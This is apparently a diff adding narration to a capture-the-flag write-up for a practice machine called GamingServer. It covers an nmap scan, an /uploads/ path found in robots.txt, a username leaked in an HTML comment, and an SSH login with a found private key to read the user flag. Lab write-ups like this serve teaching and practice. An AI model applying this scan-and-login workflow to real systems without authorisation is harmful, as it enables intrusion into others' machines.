@@ -1,4 +1,6 @@
+# GamingServer - Writeup
 
+Started by recon, to find the open ports in the machine.
 
 ```
 ◄ 0s ◎ nmap -sC -sV -p- --min-rate 1000 10.48.167.52 -o nmap-scan.txt                                                                                         □ THM-lockin/GamingServer 16:41
@@ -22,6 +24,8 @@ Nmap done: 1 IP address (1 host up) scanned in 109.15 seconds
                                                                                                                                                                                              
 ◄ 1m49s ◎
 ```
+
+We have a http port open so went to the website nothing there so I check `/robots.txt`.
 
 In `robots.txt` I found an endpoint `/uploads/`
 
@@ -91,3 +95,44 @@ Session completed
 ◄ 1s ◎
 ```
 
+Now we got the password but still we need the username, I searched the files in `/uploads` nothing there, but on reading the `index.html` source code I found this specific line
+
+```
+</body>
+<!-- john, please add some actual content to the site! lorem ipsum is horrible to look at. -->
+</html>
+```
+
+So the username is `john`, so I used this to login through ssh.
+
+```
+◄ 0s ◎ ssh -i id_rsa john@10.49.145.246                                                                                                                       □ THM-lockin/GamingServer 00:25
+** WARNING: connection is not using a post-quantum key exchange algorithm.
+** This session may be vulnerable to "store now, decrypt later" attacks.
+** The server may need to be upgraded. See https://openssh.com/pq.html
+Enter passphrase for key 'id_rsa': 
+Welcome to Ubuntu 18.04.4 LTS (GNU/Linux 4.15.0-76-generic x86_64)
+
+ * Documentation:  https://help.ubuntu.com
+ * Management:     https://landscape.canonical.com
+ * Support:        https://ubuntu.com/advantage
+
+  System information as of Fri Dec 18 19:00:31 UTC 2026
+
+  System load:  0.0               Processes:           97
+  Usage of /:   41.1% of 9.78GB   Users logged in:     0
+  Memory usage: 8%                IP address for eth0: 10.49.145.246
+  Swap usage:   0%
+
+
+0 packages can be updated.
+0 updates are security updates.
+
+
+Last login: Mon Jul 27 20:17:26 2020 from 10.8.5.10
+john@exploitable:~$ ls
+user.txt
+john@exploitable:~$ cat user.txt
+**[REDACTED]**
+john@exploitable:~$
+```
